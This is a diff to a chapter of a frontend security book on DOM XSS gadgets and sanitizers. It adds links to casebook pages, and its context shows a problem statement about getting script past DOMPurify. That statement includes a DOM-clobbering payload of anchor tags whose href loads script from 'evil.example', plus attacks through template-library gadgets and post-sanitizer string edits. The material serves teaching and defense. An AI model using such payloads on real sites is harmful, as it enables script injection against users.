@@ -2,6 +2,10 @@
 
 > Level: L6 · Part 25 · Builds on: 22, 24, 74
 
+<!-- casebook:start -->
+**On the Casebook:** [this chapter with its demo drawn as charts](https://frontendcasebook.com/book/129-dom-xss-gadgets-and-sanitizers/). Bug cases on this topic: [DOM Clobbering via id/name](https://frontendcasebook.com/dom-clobbering-id/), [Prototype Pollution in deep merge](https://frontendcasebook.com/prototype-pollution-merge/).
+<!-- casebook:end -->
+
 ## The problem
 
 A project tracker lets people format comments. The team followed chapter 22: comments go through DOMPurify, and the result is inserted with `innerHTML`. A security researcher still runs script in the app three ways. A comment containing `<a id="config"><a id="config" name="scriptUrl" href="https://evil.example/x.js">` replaces the app's `window.config` lookup, because the code reads `window.config || {}` and named elements become globals. A comment with a `data-` attribute that the app's template library evaluates runs code through the library itself. And a markdown step that edits DOMPurify's output string before insertion turns harmless markup into script when the browser parses it again.
